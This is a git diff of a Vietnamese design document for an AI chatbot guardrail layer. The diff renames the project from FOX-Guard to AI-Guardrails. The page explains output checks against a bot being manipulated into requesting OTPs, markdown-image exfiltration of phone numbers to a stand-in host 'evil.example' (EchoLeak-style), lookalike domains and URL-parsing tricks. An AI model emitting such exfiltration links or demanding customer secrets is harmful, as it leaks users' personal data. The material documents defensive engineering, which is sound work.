@@ -1,6 +1,6 @@
 # Lớp 4 — Kiểm đầu ra, policy 4 hành động và audit đã che
 
-> Cập nhật 07/11/2026. Code: `src/fox_guard/detectors/output.py`, `detectors/url.py`, `policy/engine.py`, `audit/store.py`, `guard.py`. Đọc sau [Lớp 3](lop-3-pii.md).
+> Cập nhật 07/11/2026. Code: `src/ai_guardrails/detectors/output.py`, `detectors/url.py`, `policy/engine.py`, `audit/store.py`, `guard.py`. Đọc sau [Lớp 3](lop-3-pii.md).
 
 ## 1. Lớp này chặn rủi ro gì?
 
@@ -11,7 +11,7 @@ Lớp 1–3 chỉ **báo tín hiệu** và **che PII**. Từ Lớp 4, guard bắ
 | P4: bot bị dụ **đòi** khách đưa bí mật | "Vui lòng gửi mã OTP để shop xác nhận đơn" | Thay cả câu trả lời bằng câu cảnh báo "Shop không bao giờ yêu cầu…" |
 | O1/O5: link hoặc ảnh dẫn ra ngoài | `![](https://evil.example/pixel.png?sdt=0912…)` mang SĐT đi khi khách mở chat (kiểu vụ EchoLeak) | Ảnh ngoài bị xoá, link ngoài bị gỡ, link mang PII thì chặn cả câu |
 | Tên miền giả dạng | `ѕhop.example` (chữ `ѕ` Cyrillic) | Báo `link:lookalike` (high), gỡ link |
-| Quyết định không giải thích được | Hội đồng hỏi "vì sao câu này bị chặn?" | Audit SQLite: lý do, finding, text **đã che**; lệnh `fox-guard audit why <id>` |
+| Quyết định không giải thích được | Hội đồng hỏi "vì sao câu này bị chặn?" | Audit SQLite: lý do, finding, text **đã che**; lệnh `ai-guardrails audit why <id>` |
 | PII nằm trong log | Log giữ nguyên số thật, kể cả dạng `&#53;&#55;…` | Audit chỉ nhận text đã che, xoá mọi đoạn có thể giải mã ngược |
 
 ## 2. Cách hoạt động (không cần đọc code)
@@ -25,7 +25,7 @@ Lớp 1–3 chỉ **báo tín hiệu** và **che PII**. Từ Lớp 4, guard bắ
 
 **Link guard: hai lớp.**
 - Lớp cuối là **renderer của web**. `markdown-to-jsx` chạy với HTML thô tắt; mọi `href`/`src` đều qua `checkUrlSafety()` dùng `new URL()` của trình duyệt.
-- FOX-Guard là **lớp thứ hai**. Nó gỡ link ngoài, phát hiện PII trong URL và ghi lý do vào audit.
+- AI-Guardrails là **lớp thứ hai**. Nó gỡ link ngoài, phát hiện PII trong URL và ghi lý do vào audit.
 - Host được đọc **đúng như trình duyệt đọc** (`detectors/url.py`, theo chuẩn WHATWG). `https:///evil.example`, `/\evil.example`, `shop.example@evil.example` đều ra host `evil.example`.
 - Tên miền có ký tự ngoài ASCII (`straße.example`, `ｓｈｏｐ.example`) không bao giờ khớp allowlist.
 - Link tới shop chỉ được giữ khi phần sau tên miền gồm toàn ký tự an toàn: không `%`, `@`, `(`, `\`, dấu nháy. Nhờ vậy dữ liệu mã hoá không đi theo link của shop.
@@ -42,7 +42,7 @@ Lớp 1–3 chỉ **báo tín hiệu** và **che PII**. Từ Lớp 4, guard bắ
 - SQLite chỉ lưu text đã che **không hoàn nguyên được**.
 - URL chỉ giữ `scheme://host`, không giữ userinfo.
 - Mọi đoạn mà bộ giải mã đọc được (base64, hex, entity, `\u`, `%XX`) bị thay bằng `[đã lược]`.
-- Mã người dùng được băm kèm salt lấy từ biến môi trường `FOX_AUDIT_SALT`.
+- Mã người dùng được băm kèm salt lấy từ biến môi trường `AIG_AUDIT_SALT`.
 - Khi bộ PII lỗi, audit **không lưu text**.
 
 **PII viết ở dạng mã hoá** (thêm 07/11, PR #4).
@@ -75,7 +75,7 @@ check_input("SĐT mình 0912345678, OTP: &#53;&#55;&#50;&#52;&#51;&#49;")
   action = review
   text gửi LLM = SĐT mình <PHONE_1>, OTP: [đã che]
 
-fox-guard audit why <decision_id> --db var/fox_guard.sqlite
+ai-guardrails audit why <decision_id> --db var/ai_guardrails.sqlite
   trạm=input  hành động=review  rủi ro=medium  giảm cấp=False
     unicode:encoded [medium] Decoded views: html
     pii:encoded [medium] 1 đoạn mã hoá chứa PII đã che
